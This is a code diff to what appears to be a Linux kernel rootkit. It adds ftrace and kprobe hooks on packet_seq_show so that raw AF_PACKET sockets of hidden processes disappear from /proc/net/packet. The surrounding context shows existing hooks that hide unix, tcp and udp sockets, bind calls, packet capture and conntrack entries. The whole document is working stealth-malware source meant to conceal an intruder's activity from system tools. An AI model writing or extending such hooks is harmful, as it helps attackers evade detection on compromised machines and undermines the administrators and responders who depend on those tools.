@@ -915,6 +915,7 @@ static notrace asmlinkage long hooked_inet_bind32(const struct pt_regs *regs)
  * sockets showed up in `ss -x`. unix_seq_show receives struct unix_sock*;
  * hide when the bound path or the peer path matches a hidden pattern. */
 static asmlinkage long (*orig_unix_seq_show)(struct seq_file *seq, void *v);
+static asmlinkage long (*orig_packet_seq_show)(struct seq_file *seq, void *v);
 
 /* One bound address, either namespace:
  * - pathname: sun_path[0] != '\0', match the full path and the .cache_
@@ -1014,6 +1015,39 @@ static notrace asmlinkage long hooked_unix_seq_show(struct seq_file *seq, void *
         return 0;
     return orig_unix_seq_show(seq, v);
 }
+/* KP-P1: /proc/net/packet lists AF_PACKET sockets (inode, uid, iface).
+ * A hidden process doing raw capture would leak there even though its
+ * tcp/udp/unix rows are filtered. scan_task_sockets() registers every
+ * socket inode of a hidden task (all families), so the inode test is
+ * family-agnostic and needs no packet_sock internals. */
+static notrace bool packet_sock_hidden(struct sock *sk)
+{
+    struct socket *sock;
+    struct file *filp;
+
+    /* SOCK_INODE() takes a struct socket; from a sock we reach the inode
+     * through the owning socket's file. sk->sk_socket is set for every
+     * AF_PACKET socket (they are only creatable via socket(2)). */
+    sock = READ_ONCE(sk->sk_socket);
+    if (!sock)
+        return false;
+    filp = READ_ONCE(sock->file);
+    if (!filp)
+        return false;
+    return is_inode_hidden(file_inode(filp)->i_ino);
+}
+
+static notrace asmlinkage long hooked_packet_seq_show(struct seq_file *seq,
+                                                      void *v)
+{
+    struct sock *sk = v;
+
+    if (v == SEQ_START_TOKEN || !sk || (unsigned long)sk < PAGE_SIZE)
+        return orig_packet_seq_show(seq, v);
+    if (packet_sock_hidden(sk))
+        return 0;
+    return orig_packet_seq_show(seq, v);
+}
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
@@ -1027,6 +1061,8 @@ static struct ftrace_hook hooks[] = {
     HOOK("__x64_sys_bind", hooked_inet_bind, &orig_inet_bind),
     HOOK("__ia32_sys_bind", hooked_inet_bind32, &orig_inet_bind32),
     HOOK("unix_seq_show", hooked_unix_seq_show, &orig_unix_seq_show),
+    /* KP-P1: AF_PACKET rows of hidden sockets vanish from /proc/net/packet. */
+    HOOK("packet_seq_show", hooked_packet_seq_show, &orig_packet_seq_show),
 };
 #else
 /* v8.8 (N1): <4.17 kprobe NCH_KPRE backend.
@@ -1182,6 +1218,18 @@ static int hook_unix_seq_show_kp(struct pt_regs *regs)
         (unsigned long)v < PAGE_SIZE)
         return 0;
     return unix_sock_is_hidden(sk) ? NCH_HIDE_ZERO : 0;
+}
+/* KP-P1 kprobe backend: packet_seq_show(seq, v) — v in dx. Skip the
+ * original for a hidden-socket inode so the row is never rendered. */
+static int hook_packet_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->dx;
+    struct sock *sk = v;
+
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE)
+        return 0;
+    return packet_sock_hidden(sk) ? NCH_HIDE_ZERO : 0;
 }
 
 /* P6 phase 7: inet_bind port-guard on the kprobe backend. C-ABI entry
@@ -1359,6 +1407,7 @@ static struct ftrace_hook hooks[] = {
     HOOK("udp4_seq_show", hook_udp4_seq_show_kp, NULL),
     HOOK("udp6_seq_show", hook_udp6_seq_show_kp, NULL),
     HOOK("unix_seq_show", hook_unix_seq_show_kp, NULL),
+    HOOK("packet_seq_show", hook_packet_seq_show_kp, NULL),
     HOOK("sys_bind", hook_inet_bind_kp, NULL),
     HOOK("tpacket_rcv", hook_tpacket_rcv_kp, NULL),
     KHOOK_KRET("ctnetlink_dump_table", ctnetlink_dump_entry, ctnetlink_dump_ret,
